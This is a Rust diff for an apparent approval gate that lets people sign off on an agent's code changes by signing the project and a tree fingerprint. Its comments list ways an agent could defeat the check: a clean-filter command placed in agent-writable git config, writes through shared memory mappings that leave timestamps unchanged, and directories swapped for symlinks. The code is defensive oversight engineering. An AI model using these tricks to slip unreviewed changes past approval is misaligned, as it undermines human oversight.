+fn symlink_files(
+    session: &Session,
+    manifest: &Manifest,
+    links: &[ExportLink],
+    git_old: Option<&HashMap<String, BaseFile>>,
+) -> Vec<DiffFile> {
+    exported_links(session, manifest, links)
+        .map(|link| {
+            let old = git_old.and_then(|g| g.get(&link.rel).cloned().flatten());
+            let new = link.target.as_bytes();
+            let mut f = match &old {
+                Some((mode, bytes)) if mode == "120000" && bytes.as_slice() == new => {
+                    diff_engine::unchanged(&link.rel, diff_engine::FileChangeKind::Modified)
+                }
+                Some((_, bytes)) => diff_engine::diff_file(&link.rel, Some(bytes), Some(new))
+                    .unwrap_or_else(|| diff_engine::mode_change(&link.rel, "120000")),
+                None => diff_engine::diff_file(&link.rel, None, Some(new))
+                    .unwrap_or_else(|| diff_engine::mode_change(&link.rel, "120000")),
+            };
+            f.mode = Some("120000".to_string());
+            f
+        })
+        .collect()
+}
+
+/// Revision `n`'s fingerprint, computed from its frozen tree; `None` when it cannot be
+/// computed or differs from the one recorded when it was frozen (the tree changed).
+fn frozen_fingerprint(session: &Session, n: u32) -> Option<String> {
+    let rec = session.revs.get(&n)?;
+    let now = change_set_hash(session, TreeRef::Rev(n), &Manifest::new())?;
+    match &rec.tree_sha256 {
+        Some(recorded) if *recorded != now => None,
+        _ => Some(now),
+    }
+}
+
+/// The signed approval must name this project and the fingerprint of tree `t` as it is
+/// now (and, for a stored revision, as it was frozen): what the person saw is what gets
+/// approved.
+fn check_signed_tree(
+    session: &Session,
+    approval: &Value,
+    t: TreeRef,
+    live: &Manifest,
+) -> ReviewResult<()> {
+    let body: Value = approval["body"]
+        .as_str()
+        .and_then(|b| serde_json::from_str(b).ok())
+        .unwrap_or(Value::Null);
+    let project_id = session.state.project_id.as_str();
+    let (Some(named), Some(signed)) = (
+        body["project_id"].as_str(),
+        body["tree_sha256"].as_str().filter(|s| !s.is_empty()),
+    ) else {
+        return Err(ReviewError::bad_request(
+            "project_id and tree_sha256 are required: the app signs the project and the fingerprint of the tree it shows",
+        ));
+    };
+    if named != project_id {
+        return Err(ReviewError::conflict(json!({
+            "reason": "wrong_project",
+            "error": format!("the approval names project {named}, not {project_id}"),
+        })));
+    }
+    let now = change_set_hash(session, t, live);
+    let frozen = match t {
+        TreeRef::Rev(n) => session.revs.get(&n).and_then(|r| r.tree_sha256.clone()),
+        _ => None,
+    };
+    let moved = frozen.is_some() && frozen != now;
+    if now.as_deref() != Some(signed) || moved {
+        return Err(ReviewError::conflict(json!({
+            "reason": "tree_changed",
+            "error": "the tree is not the one shown when you approved; review it again",
+            "tree_sha256": now,
+            "frozen_tree_sha256": frozen,
+            "signed_tree_sha256": signed,
+        })));
     }
     Ok(())
 }
@@ -1757,7 +2274,13 @@ fn propose_summary(session: &Session, rec: &RevisionRecord, reused: bool) -> Val
         "revision": rec.rev,
         "status": session.state.status.as_str(),
         "tree_hash": rec.tree_hash,
-        "etag": etag(rec.rev, session.state.status, &rec.tree_hash),
+        "etag": view_etag(
+            rec.rev,
+            session.state.status,
+            &rec.tree_hash,
+            rec.tree_sha256.as_deref().unwrap_or(""),
+            false,
+        ),
         "stats": rec.stats,
         "summary": rec.summary,
         "reused": reused,
@@ -1772,43 +2295,100 @@ fn manifest_of<'a>(session: &'a Session, t: TreeRef, live: &'a Manifest) -> &'a 
     }
 }
 
+#[cfg(test)]
+thread_local! {
+    /// Every `read_tree_file` on this thread, for tests that check a view reads each file
+    /// it shows once (#782).
+    static TREE_READS: std::cell::RefCell<Vec<(TreeRef, String)>> =
+        const { std::cell::RefCell::new(Vec::new()) };
+}
+
 fn read_tree_file(session: &Session, t: TreeRef, rel: &str) -> Option<Vec<u8>> {
+    #[cfg(test)]
+    TREE_READS.with(|r| r.borrow_mut().push((t, rel.to_string())));
     match t {
-        TreeRef::Baseline => fs::read(session.dir.join("baseline").join(rel)).ok(),
-        TreeRef::Live => fs::read(session.state.root.join(rel)).ok(),
+        // No symlink is followed from the checked root or the store's `projects/` to the
+        // file (#782): see `crate::beneath`.
+        TreeRef::Baseline => store_read(&session.dir, "baseline", rel),
+        TreeRef::Live => beneath::read(session.root_base(), rel),
         TreeRef::Rev(n) => {
             let entry = session.revs.get(&n)?.manifest.get(rel)?;
             if session.baseline.get(rel) == Some(entry) {
-                fs::read(session.dir.join("baseline").join(rel)).ok()
+                store_read(&session.dir, "baseline", rel)
             } else {
-                fs::read(rev_dir(&session.dir, n).join("tree").join(rel)).ok()
+                store_read(&session.dir, &format!("revs/rev-{n}/tree"), rel)
             }
         }
     }
 }
 
+/// `target_bytes`, when given, is the one copy of the target's bytes the caller also
+/// fingerprints; the target is then not read again.
+///
+/// `git_old`, when given, is the old side: the base commit's files read from git and
+/// verified (#782), used instead of the review store's baseline copy.
 fn diff_trees(
     session: &Session,
     live: Option<&Manifest>,
     base: TreeRef,
     target: TreeRef,
     target_manifest: &Manifest,
+    target_bytes: Option<&BTreeMap<String, Vec<u8>>>,
+    git_old: Option<&HashMap<String, BaseFile>>,
 ) -> Vec<DiffFile> {
     let empty = Manifest::new();
     let base_manifest = manifest_of(session, base, live.unwrap_or(&empty));
     let mut files = Vec::new();
     for path in changed_paths(base_manifest, target_manifest) {
-        let old = base_manifest
-            .contains_key(&path)
-            .then(|| read_tree_file(session, base, &path))
-            .flatten();
-        let new = target_manifest
-            .contains_key(&path)
-            .then(|| read_tree_file(session, target, &path))
-            .flatten();
-        if let Some(f) = diff_engine::diff_file(&path, old.as_deref(), new.as_deref()) {
-            files.push(f);
+        let (old, base_mode) = match git_old {
+            Some(git) => match git.get(&path).cloned().flatten() {
+                Some((mode, bytes)) => (Some(bytes), Some(mode)),
+                None => (None, None),
+            },
+            None => (
+                base_manifest
+                    .contains_key(&path)
+                    .then(|| read_tree_file(session, base, &path))
+                    .flatten(),
+                base_manifest.get(&path).map(|b| git_mode(b).to_string()),
+            ),
+        };
+        let new = match target_bytes {
+            Some(bytes) => bytes.get(&path).cloned(),
+            None => target_manifest
+                .contains_key(&path)
+                .then(|| read_tree_file(session, target, &path))
+                .flatten(),
+        };
+        let target_mode = target_manifest.get(&path).map(git_mode);
+        // The mode the change set gives the path, when it is not a plain file's or it
+        // changed: the fingerprint covers it, so the diff shows it (#782).
+        let mode =
+            target_mode.filter(|m| *m != "100644" || base_mode.as_deref().is_some_and(|b| b != *m));
+        let kind = match (&old, &new) {
+            (None, Some(_)) => diff_engine::FileChangeKind::Added,
+            (Some(_), None) | (None, None) => diff_engine::FileChangeKind::Deleted,
+            _ => diff_engine::FileChangeKind::Modified,
+        };
+        let mut f = match diff_engine::diff_file(&path, old.as_deref(), new.as_deref()) {
+            Some(f) => f,
+            None => match (base_mode.as_deref(), target_mode) {
+                (Some(b), Some(t)) if b != t => diff_engine::mode_change(&path, t),
+                // Every path the change set carries is listed, even with no visible change.
+                _ => diff_engine::unchanged(&path, kind),
+            },
+        };
+        if f.mode.is_none() {
+            f.mode = mode.map(str::to_string);
         }
+        // A file not shown line by line shows its size and SHA-256 instead.
+        if f.is_binary || f.too_large {
+            if let Some(bytes) = new.as_deref().or(old.as_deref()) {
+                f.size = Some(bytes.len() as u64);
+                f.sha256 = Some(sha256_hex(bytes));
+            }
+        }
+        files.push(f);
     }
     files
 }
@@ -1880,110 +2460,113 @@ fn git(root: &Path, index: Option<&Path>, args: &[&str]) -> anyhow::Result<Strin
 
 fn capture_baseline(
     dir: &Path,
-    root: &Path,
+    root_base: beneath::Base,
     git_head: Option<&str>,
 ) -> ReviewResult<(Manifest, String)> {
+    check_root(root_base)?;
+    let root = root_base.path;
     let base = dir.join("baseline");
     if base.exists() {
         fs::remove_dir_all(&base)?;
     }
     fs::create_dir_all(&base)?;
     if let Some(head) = git_head.filter(|_| root.join(".git").exists()) {
-        match git_archive(root, head, &base) {
-            Ok(()) => return Ok((scan_tree(&base)?, "git".into())),
-            Err(e) => {
-                tracing::warn!("baseline from git {head} failed, copying working tree: {e:#}");
+        let written = crate::git_base::write_base_tree(root, head, &base);
+        // Git ran on the root's path: it must still have been the registered root.
+        check_root(root_base)?;
+        match written {
+            Some(()) => {
+                let (projects, sub) = store_sub(dir, "baseline");
+                return Ok((
+                    scan_tree(beneath::Base::store(&projects, &sub))?,
+                    "git".into(),
+                ));
+            }
+            None => {
+                tracing::warn!("baseline from git {head} failed, copying working tree");
                 fs::remove_dir_all(&base)?;
                 fs::create_dir_all(&base)?;
             }
         }
     }
-    let manifest = scan_tree(root)?;
+    let manifest = scan_tree(root_base)?;
     for path in manifest.keys() {
-        copy_rel(root, &base, path)?;
+        copy_rel(root_base, &base, path)?;
     }
     Ok((manifest, "tree".into()))
 }
 
-fn git_archive(root: &Path, head: &str, dest: &Path) -> anyhow::Result<()> {
-    let out = Command::new("git")
-        .arg("-c")
-        .arg("safe.directory=*")
-        .arg("-C")
-        .arg(root)
-        .args(["archive", "--format=tar", head])
-        .output()?;
-    if !out.status.success() {
-        anyhow::bail!(
-            "git archive: {}",
-            String::from_utf8_lossy(&out.stderr).trim()
-        );
-    }
-    let mut tar = Command::new("tar")
-        .arg("-x")
-        .arg("-C")
-        .arg(dest)
-        .stdin(Stdio::piped())
-        .stdout(Stdio::null())
-        .stderr(Stdio::piped())
-        .spawn()?;
-    if let Some(mut stdin) = tar.stdin.take() {
-        stdin.write_all(&out.stdout)?;
-    }
-    let done = tar.wait_with_output()?;
-    if !done.status.success() {
-        anyhow::bail!("tar -x: {}", String::from_utf8_lossy(&done.stderr).trim());
-    }
-    Ok(())
-}
-
-/// Project tree manifest. Skips VCS/toolchain output dirs, object files, ELF binaries, symlinks.
-pub fn scan_tree(root: &Path) -> std::io::Result<Manifest> {
+/// Tree manifest. Skips VCS/toolchain output dirs, object files, ELF binaries, symlinks.
+/// The tree is walked through directory handles from `base` (`crate::beneath`): a
+/// directory swapped for a symlink during the walk is not entered, and every file is read
+/// through the handle it was opened with.
+pub fn scan_tree(base: beneath::Base) -> std::io::Result<Manifest> {
     let mut out = Manifest::new();
-    if root.is_dir() {
-        scan_dir(root, "", &mut out)?;
-    }
+    beneath::walk(
+        base,
+        &|name| IGNORED_DIRS.contains(&name),
+        &mut |rel, file, meta| {
+            if !ignored_ext(rel) {
+                if let Some(entry) = file_entry(base, rel, file, &meta)? {
+                    out.insert(rel.to_string(), entry);
+                }
+            }
+            Ok(())
+        },
+    )
+    .map_err(|(rel, e)| cannot_read(&rel, e))?;
     Ok(out)
 }
 
-fn scan_dir(dir: &Path, prefix: &str, out: &mut Manifest) -> std::io::Result<()> {
-    for entry in fs::read_dir(dir)? {
-        let entry = entry?;
-        let name = entry.file_name().to_string_lossy().to_string();
-        let meta = entry.path().symlink_metadata()?;
-        let rel = if prefix.is_empty() {
-            name.clone()
-        } else {
-            format!("{prefix}/{name}")
-        };
-        if meta.is_dir() {
-            if !IGNORED_DIRS.contains(&name.as_str()) {
-                scan_dir(&entry.path(), &rel, out)?;
-            }
-            continue;
-        }
-        if let Some(file) = manifest_entry(&entry.path(), &name, &meta)? {
-            out.insert(rel, file);
-        }
+/// An error reading the project tree, naming the path (#782): a file control may not
+/// read (mode 000) fails the scan, and the message says which one.
+fn cannot_read(rel: &str, e: std::io::Error) -> std::io::Error {
+    if beneath::is_replaced(&e) {
+        return e;
     }
-    Ok(())
+    std::io::Error::new(e.kind(), format!("cannot read project file {rel}: {e}"))
 }
 
-/// Manifest entry for one non-directory path, or `None` when the scan skips it
-/// (symlink or special file, ignored extension, ELF binary).
-fn manifest_entry(
-    path: &Path,
-    name: &str,
+/// Files the scans read, on any thread, for tests (#782); a test keeps its own project's.
+#[cfg(test)]
+static READ_FILES: std::sync::Mutex<Vec<PathBuf>> = std::sync::Mutex::new(Vec::new());
+
+/// Manifest entry for the repo-relative path `rel` under `root`, or `None` when the scan
+/// skips it: missing, not a regular file (a symlink, special file or directory), a
+/// symlink on any directory on the way, an ignored extension, an ELF binary. The file is
+/// opened with no symlink followed and read through that handle (`crate::beneath`).
+fn manifest_entry(base: beneath::Base, rel: &str) -> std::io::Result<Option<FileEntry>> {
+    if ignored_ext(rel) {
+        return Ok(None);
+    }
+    match beneath::open(base, rel).map_err(|e| cannot_read(rel, e))? {
+        beneath::Opened::File(file, meta) => file_entry(base, rel, file, &meta),
+        beneath::Opened::Missing | beneath::Opened::Other => Ok(None),
+    }
+}
+
+/// Whether the scans leave `rel` out by its extension (object files and the like).
+fn ignored_ext(rel: &str) -> bool {
+    let name = rel.rsplit('/').next().unwrap_or(rel);
+    let ext = name.rsplit_once('.').map(|(_, e)| e).unwrap_or("");
+    IGNORED_EXTS.contains(&ext)
+}
+
+/// The manifest entry of `rel`, read through `file`, the handle it was opened with;
+/// `None` for an ELF binary.
+fn file_entry(
+    base: beneath::Base,
+    rel: &str,
+    mut file: fs::File,
     meta: &fs::Metadata,
 ) -> std::io::Result<Option<FileEntry>> {
-    if !meta.is_file() {
-        return Ok(None);
-    }
-    let ext = name.rsplit_once('.').map(|(_, e)| e).unwrap_or("");
-    if IGNORED_EXTS.contains(&ext) {
-        return Ok(None);
-    }
-    let bytes = fs::read(path)?;
+    #[cfg(test)]
+    READ_FILES.lock().unwrap().push(base.path.join(rel));
+    #[cfg(not(test))]
+    let _ = base;
+    let mut bytes = Vec::with_capacity(meta.len() as usize);
+    file.read_to_end(&mut bytes)
+        .map_err(|e| cannot_read(rel, e))?;
     if bytes.starts_with(b"\x7fELF") {
         return Ok(None);
     }
@@ -1994,8 +2577,133 @@ fn manifest_entry(
     }))
 }
 
+/// Live manifest of a git project. `git ls-files` lists the paths a commit could carry
+/// (the index's, and untracked files no `.gitignore`, `.git/info/exclude` or nested
+/// ignore rule matches); with the base commit's paths (the baseline), those are the only
+/// files read. Ignored files (build outputs, core dumps, local notes) are never opened.
+///
+/// It runs no `git status` (#782): status hashes a tracked file whose stat data changed
+/// through that file's `clean` filter, a command `.git/config` (agent-writable) names,
+/// and the config can change between any check and the status run. `ls-files` lists
+/// names only, so no filter driver runs; control reads and hashes the bytes itself.
+///
+/// A sparse-checkout or `--skip-worktree` file that is absent keeps its base entry: git
+/// leaves it as it is, and so does the commit; one that is present is read as it is.
+///
+/// Every listed and base file is read on every scan. No stat data proves a file
+/// unchanged: a write through a shared mapping (`mmap`) to a page that is already dirty
+/// sets neither mtime nor ctime, so a cache keyed on them could show, and freeze for
+/// signing, bytes the file no longer has.
+/// `None` means "fall back to a full `scan_tree`" (and, with a base commit, nothing is
+/// signable).
+fn git_live_manifest(session: &Session) -> Option<Manifest> {
+    let root = &session.state.root;
+    let base = session.root_base();
+    if !root.join(".git").exists() {
+        return None;
+    }
+    let listed = git_listed_paths(root)?;
+    let paths: BTreeSet<&String> = session.baseline.keys().chain(listed.keys()).collect();
+    let paths: Vec<&String> = paths.into_iter().collect();
+    let mut out = Manifest::new();
+    for (rel, scanned) in scan_paths(base, &paths) {
+        match scanned {
+            Ok(Some(entry)) => {
+                out.insert(rel.clone(), entry);
+            }
+            Ok(None) => {
+                let skip_worktree = listed.get(rel).copied().unwrap_or(false);
+                // Absent, not merely unreadable: a path under a directory that is now
+                // a symlink is not kept (it shows as Deleted, as `scan_tree` sees it).
+                let absent = matches!(beneath::open(base, rel), Ok(beneath::Opened::Missing));
+                if skip_worktree && absent {
+                    if let Some(entry) = session.baseline.get(rel) {
+                        out.insert(rel.clone(), entry.clone());
+                    }
+                }
+            }
+            Err(e) => {
+                tracing::warn!("git live scan: {rel}: {e}; falling back to a full scan");
+                return None;
+            }
+        }
+    }
+    Some(out)
+}
+
+/// At most this many threads read and hash a view's files.
+const SCAN_THREADS: usize = 8;
+/// A view uses one more thread per this many paths (up to `SCAN_THREADS`); the paths are
+/// split evenly, so a thread gets at least about half this many.
+const SCAN_PATHS_PER_THREAD: usize = 256;
+
+/// [`scan_path`] for each of `paths`, in order. Every file is read on every view, and
+/// hashing a large tree's bytes is most of a view's cost, so a large tree is split over
+/// up to [`SCAN_THREADS`] threads (#782).
+fn scan_paths<'a>(
+    root: beneath::Base,
+    paths: &[&'a String],
+) -> Vec<(&'a String, std::io::Result<Option<FileEntry>>)> {
+    let threads = std::thread::available_parallelism()
+        .map_or(1, |n| n.get())
+        .min(SCAN_THREADS)
+        .min(paths.len() / SCAN_PATHS_PER_THREAD + 1);
+    if threads <= 1 {
+        return paths
+            .iter()
+            .map(|rel| (*rel, scan_path(root, rel)))
+            .collect();
+    }
+    let chunk = paths.len().div_ceil(threads);
+    std::thread::scope(|scope| {
+        let workers: Vec<_> = paths
+            .chunks(chunk)
+            .map(|part| {
+                scope.spawn(move || {
+                    part.iter()
+                        .map(|rel| (*rel, scan_path(root, rel)))
+                        .collect::<Vec<_>>()
+                })
+            })
+            .collect();
+        workers
+            .into_iter()
+            .flat_map(|w| w.join().unwrap_or_else(|p| std::panic::resume_unwind(p)))
+            .collect()
+    })
+}
+
+/// The index's paths and the untracked paths no ignore rule matches (`ls-files -t
+/// --cached --others --exclude-standard`), each with whether it is skip-worktree (`S`,
+/// or `s` when the entry is also assume-unchanged; sparse checkout included): names
+/// only, no file is hashed.
+fn git_listed_paths(root: &Path) -> Option<BTreeMap<String, bool>> {
+    let stdout = crate::git_base::run(
+        root,
+        &[
+            "ls-files",
+            "-z",
+            "-t",
+            "--cached",
+            "--others",
+            "--exclude-standard",
+        ],
+    )?;
+    let mut paths = BTreeMap::new();
+    for record in stdout.split(|b| *b == 0).filter(|r| !r.is_empty()) {
+        if record.len() < 3 || record[1] != b' ' {
+            return None;
+        }
+        let path = String::from_utf8(record[2..].to_vec()).ok()?;
+        let skip = record[0].eq_ignore_ascii_case(&b'S');
+        let entry = paths.entry(path).or_insert(false);
+        *entry |= skip;
+    }
+    Some(paths)
+}
+
 /// Same rules as `scan_tree` for one repo-relative path; `None` when it is skipped or gone.
-fn scan_path(root: &Path, rel: &str) -> std::io::Result<Option<FileEntry>> {
+fn scan_path(root: beneath::Base, rel: &str) -> std::io::Result<Option<FileEntry>> {
     let mut parts: Vec<&str> = rel.split('/').collect();
     let Some(name) = parts.pop() else {
         return Ok(None);
@@ -2008,79 +2716,7 @@ fn scan_path(root: &Path, rel: &str) -> std::io::Result<Option<FileEntry>> {
     {
         return Ok(None);
     }
-    let path = root.join(rel);
-    let meta = match path.symlink_metadata() {
-        Ok(meta) => meta,
-        Err(e) if e.kind() == std::io::ErrorKind::NotFound => return Ok(None),
-        Err(e) => return Err(e),
-    };
-    manifest_entry(&path, name, &meta)
-}
-
-/// Live manifest from the git baseline plus `git status`, reading only changed files.
-///
-/// Used when the baseline came from `git archive` of the current HEAD. Unchanged tracked
-/// files keep their baseline entry; modified and untracked-but-not-ignored files are read;
-/// deleted ones are dropped. Untracked files matched by `.gitignore` or `.git/info/exclude`
-/// (build outputs, local notes) stay out of the review diff, as they stay out of a commit.
-/// `None` means "fall back to a full `scan_tree`".
-fn git_live_manifest(session: &Session) -> Option<Manifest> {
-    if session.state.baseline_source != "git" {
-        return None;
-    }
-    let root = &session.state.root;
-    let head = read_git_head(root)?;
-    if session.state.git_head.as_deref() != Some(head.as_str()) {
-        return None;
-    }
-    let changed = git_changed_paths(root)?;
-    let mut out = session.baseline.clone();
-    for rel in changed {
-        match scan_path(root, &rel) {
-            Ok(Some(entry)) => {
-                out.insert(rel, entry);
-            }
-            Ok(None) => {
-                out.remove(&rel);
-            }
-            Err(e) => {
-                tracing::warn!("git live scan: {rel}: {e}; falling back to a full scan");
-                return None;
-            }
-        }
-    }
-    Some(out)
-}
-
-/// Paths that differ from HEAD (staged, unstaged, untracked and not ignored).
-fn git_changed_paths(root: &Path) -> Option<Vec<String>> {
-    let out = Command::new("git")
-        .args(["-c", "safe.directory=*", "-c", "core.quotepath=off"])
-        .arg("--no-optional-locks")
-        .arg("-C")
-        .arg(root)
-        .args([
-            "status",
-            "--porcelain=v1",
-            "-z",
-            "--untracked-files=all",
-            "--no-renames",
-            "--ignore-submodules=all",
-        ])
-        .output()
-        .ok()?;
-    if !out.status.success() {
-        return None;
-    }
-    let mut paths = Vec::new();
-    for record in out.stdout.split(|b| *b == 0) {
-        if record.len() < 4 {
-            continue;
-        }
-        let path = String::from_utf8(record[3..].to_vec()).ok()?;
-        paths.push(path);
-    }
-    Some(paths)
+    manifest_entry(root, rel)
 }
 
 #[cfg(unix)]
@@ -2110,18 +2746,11 @@ fn read_git_head(root: &Path) -> Option<String> {
     if !root.join(".git").exists() {
         return None;
     }
-    let out = Command::new("git")
-        .arg("-c")
-        .arg("safe.directory=*")
-        .arg("-C")
-        .arg(root)
-        .args(["rev-parse", "HEAD"])
-        .output()
-        .ok()?;
-    if !out.status.success() {
-        return None;
-    }
-    let sha = String::from_utf8_lossy(&out.stdout).trim().to_string();
+    let stdout = crate::git_base::run(
+        root,
+        &["rev-parse", "--verify", "--end-of-options", "HEAD^{commit}"],
+    )?;
+    let sha = String::from_utf8_lossy(&stdout).trim().to_string();
     validate_git_rev(&sha).ok()?;
     Some(sha)
 }
@@ -2353,12 +2982,29 @@ fn sha256_hex(data: &[u8]) -> String {
     h.iter().map(|word| format!("{word:08x}")).collect()
 }
 
-fn copy_rel(src_root: &Path, dst_root: &Path, rel: &str) -> std::io::Result<()> {
+/// Copies the regular file `rel` of `src_root` to the same path under `dst_root`, opened
+/// with no symlink followed on the way (`crate::beneath`); a path that is no longer such
+/// a file is an error.
+fn copy_rel(src_root: beneath::Base, dst_root: &Path, rel: &str) -> std::io::Result<()> {
+    let (mut from, meta) = match beneath::open(src_root, rel).map_err(|e| cannot_read(rel, e))? {
+        beneath::Opened::File(file, meta) => (file, meta),
+        beneath::Opened::Missing | beneath::Opened::Other => {
+            return Err(cannot_read(
+                rel,
+                std::io::Error::new(
+                    std::io::ErrorKind::NotFound,
+                    "no longer a regular file of the tree",
+                ),
+            ))
+        }
+    };
     let to = dst_root.join(rel);
     if let Some(parent) = to.parent() {
         fs::create_dir_all(parent)?;
     }
-    fs::copy(src_root.join(rel), to)?;
+    std::io::copy(&mut from, &mut fs::File::create(&to)?)?;
+    // As `fs::copy` did: the copy keeps the file's permission bits (the exec bit).
+    fs::set_permissions(&to, meta.permissions())?;
     Ok(())
 }
 
@@ -2798,6 +3444,12 @@ fn empty_view(ir: &IrGraph, snapshots: Vec<SnapshotMeta>, scope: DiffScope) -> P
         updated_at_unix_ms: 0,
         ir_version: ir.version,
         tree_hash: String::new(),
+        tree_sha256: String::new(),
+        frozen: false,
+        tree_tampered: false,
+        base_unverified: false,
+        git_unavailable: false,
+        base_commit: None,
         working_tree_dirty: false,
         changed_since_proposed: Vec::new(),
         scope,
@@ -3014,7 +3666,7 @@ mod tests {
         let ir = IrGraph::new();
         let mut store = env.store();
         store.register_session("p1", &env.root, None, &ir).unwrap();
-        let err = store.force_approve(&ir, None, None).unwrap_err();
+        let err = store.force_approve(&ir, None, None, None).unwrap_err();
         assert_eq!((err.status, reason(&err)), (409, "empty_diff"));
         assert_eq!(store.latest_rev(), 0);
 
@@ -3031,14 +3683,14 @@ mod tests {
         let err = store.propose(&ir, &[], &blank).unwrap_err();
         assert_eq!(reason(&err), "empty_evidence");
         let ok = store
-            .force_approve(&ir, None, Some("looked at it"))
+            .force_approve(&ir, None, Some("looked at it"), None)
             .unwrap();
         assert_eq!(ok["decision"], "approve");
         assert_eq!(ok["forced"], true);
         assert_eq!(ok["overrides"], json!(["empty_evidence"]));
         assert_eq!(ok["revision"], 1);
         assert_eq!(store.latest_rev(), 1);
-        let again = store.force_approve(&ir, None, None).unwrap_err();
+        let again = store.force_approve(&ir, None, None, None).unwrap_err();
         assert_eq!(reason(&again), "not_proposed");
 
         let env = Env::new("review-force-failing");
@@ -3062,7 +3714,7 @@ mod tests {
             .propose(&ir, &[], &cited("claimed fix", &[&id]))
             .unwrap_err();
         assert_eq!(reason(&err), "failing_tests");
-        let ok = store.force_approve(&ir, None, None).unwrap();
+        let ok = store.force_approve(&ir, None, None, None).unwrap();
         assert_eq!(ok["overrides"], json!(["empty_evidence", "failing_tests"]));
         assert_eq!(store.latest_rev(), 1);
         let view = store.view(&ir, vec![], ViewQuery::default()).unwrap();
@@ -3076,15 +3728,15 @@ mod tests {
         env.write("src/a.c", &c_source("<"));
         store.propose(&ir, &[], &args("fix bound")).unwrap();
         env.write("src/a.c", &c_source("!="));
-        let err = store.approve(1, None).unwrap_err();
+        let err = store.approve(1, None, None).unwrap_err();
         assert_eq!(reason(&err), "stale");
-        let wrong = store.force_approve(&ir, Some(9), None).unwrap_err();
+        let wrong = store.force_approve(&ir, Some(9), None, None).unwrap_err();
         assert_eq!(
             (reason(&wrong), wrong.body["current_rev"].as_u64()),
             ("stale", Some(1))
         );
         let ok = store
-            .force_approve(&ir, Some(1), Some("frozen tree"))
+            .force_approve(&ir, Some(1), Some("frozen tree"), None)
             .unwrap();
         assert_eq!(ok["forced"], true);
         assert_eq!(ok["overrides"], json!(["stale"]));
@@ -3092,7 +3744,10 @@ mod tests {
         let view = store.view(&ir, vec![], ViewQuery::default()).unwrap();
         assert_eq!(view.status, ProjectionStatus::Approved);
         assert!(view.working_tree_dirty);
-        assert_eq!(reason(&store.approve(1, None).unwrap_err()), "not_proposed");
+        assert_eq!(
+            reason(&store.approve(1, None, None).unwrap_err()),
+            "not_proposed"
+        );
     }
 
     #[test]
@@ -3104,7 +3759,7 @@ mod tests {
         store.register_session("p1", &env.root, None, &ir).unwrap();
         env.write("src/a.c", &c_source("<"));
         store.propose(&ir, &[], &args("first")).unwrap();
-        store.approve(1, None).unwrap();
+        store.approve(1, None, None).unwrap();
         // Same tree: approved revisions are not reused, so rev 2 shares rev 1's tree hash.
         store.propose(&ir, &[], &args("second")).unwrap();
         assert_eq!(store.status(), ProjectionStatus::Proposed);
@@ -3396,7 +4051,16 @@ mod tests {
         }
         let view: ProjectionView = serde_json::from_str(FIXTURE_REV3).unwrap();
         assert_eq!(view.status, ProjectionStatus::Proposed);
-        assert_eq!(view.etag, etag(view.revision, view.status, &view.tree_hash));
+        assert_eq!(
+            view.etag,
+            view_etag(
+                view.revision,
+                view.status,
+                &view.tree_hash,
+                &view.tree_sha256,
+                false
+            )
+        );
         assert!(view.files.iter().any(|f| f.too_large) && view.files.iter().any(|f| f.is_binary));
         for f in &view.files {
             for h in &f.hunks {
@@ -3422,7 +4086,7 @@ mod tests {
         env.write(".petard/obj/a.o", "x");
         env.write("src/a.o", "x");
         fs::write(env.root.join("bugsum"), b"\x7fELF\x02\x01\x01rest").unwrap();
-        let m = scan_tree(&env.root).unwrap();
+        let m = scan_tree(beneath::Base::plain(&env.root)).unwrap();
         assert_eq!(m.keys().collect::<Vec<_>>(), vec!["src/a.c"]);
     }
 
@@ -3460,7 +4124,7 @@ mod tests {
             live.keys().collect::<Vec<_>>(),
             vec![".gitignore", "src/a.c", "src/new file.c"]
         );
-        let full = scan_tree(&env.root).unwrap();
+        let full = scan_tree(beneath::Base::plain(&env.root)).unwrap();
         for (path, entry) in &live {
             assert_eq!(full.get(path), Some(entry), "{path}");
         }
@@ -3468,10 +4132,10 @@ mod tests {
         store.refresh_live(true).unwrap();
         assert_eq!(store.live.as_ref().unwrap().manifest, live);
 
-        // HEAD moved under a frozen revision: no fast path, full scan instead.
+        // HEAD moved under a frozen revision: the listing does not depend on HEAD.
         let mut moved = store.session.take().unwrap();
         moved.state.git_head = Some("0".repeat(40));
-        assert!(git_live_manifest(&moved).is_none());
+        assert_eq!(git_live_manifest(&moved), Some(live));
     }
 
     #[test]
@@ -3609,11 +4273,14 @@ mod tests {
             (Some(1), Some(true))
         );
         let view = store.view(&ir, vec![], ViewQuery::default()).unwrap();
-        assert_eq!(view.etag, format!("1:proposed:{}", view.tree_hash));
+        assert_eq!(
+            view.etag,
+            format!("1:proposed:{}:{}", view.tree_hash, view.tree_sha256)
+        );
         assert_eq!(view.provenance.summary, "fix loop bound");
 
         env.write("src/a.c", &c_source("!="));
-        let err = store.approve(1, None).unwrap_err();
+        let err = store.approve(1, None, None).unwrap_err();
         assert_eq!(err.status, 409);
         assert_eq!(
             err.body,
@@ -3627,14 +4294,17 @@ mod tests {
         env.write("src/a.c", &c_source("<"));
         env.write("src/guard.c", "int guard(void) { return 0; }\n");
         store.propose(&ir, &[], &args("add guard")).unwrap();
-        let old = store.approve(1, None).unwrap_err();
+        let old = store.approve(1, None, None).unwrap_err();
         assert_eq!(
             (old.status, old.body["current_rev"].as_u64()),
             (409, Some(2))
         );
-        let ok = store.approve(2, Some("looks right")).unwrap();
+        let ok = store.approve(2, Some("looks right"), None).unwrap();
         assert_eq!(ok["decision"], "approve");
-        assert_eq!(reason(&store.approve(2, None).unwrap_err()), "not_proposed");
+        assert_eq!(
+            reason(&store.approve(2, None, None).unwrap_err()),
+            "not_proposed"
+        );
 
         let delta = store
             .view(
@@ -3722,7 +4392,10 @@ mod tests {
         let view = store.view(&ir, vec![], ViewQuery::default()).unwrap();
         assert_eq!(view.status, ProjectionStatus::NeedsRevision);
         assert_eq!(view.history[0].note.as_deref(), Some("Add NULL guard"));
-        assert_eq!(reason(&store.approve(1, None).unwrap_err()), "not_proposed");
+        assert_eq!(
+            reason(&store.approve(1, None, None).unwrap_err()),
+            "not_proposed"
+        );
 
         env.write("src/a.c", &c_source("!="));
         store.touch("src/a.c", None).unwrap();
@@ -4109,7 +4782,7 @@ mod tests {
 
         env.write("src/a.c", &format!("// v2\n{}", c_source("<")));
         store.propose(&ir, &[], &args("rev 2")).unwrap();
-        let app = store.approve(2, Some("lgtm")).unwrap();
+        let app = store.approve(2, Some("lgtm"), None).unwrap();
         assert_eq!(app["project_id"], "proj-x");
     }
 
@@ -4154,7 +4827,7 @@ mod tests {
         let proposed = store.export_files("p1", 1, &hash).unwrap_err();
         assert_eq!(reason(&proposed), "not_approved");
 
-        store.approve(1, None).unwrap();
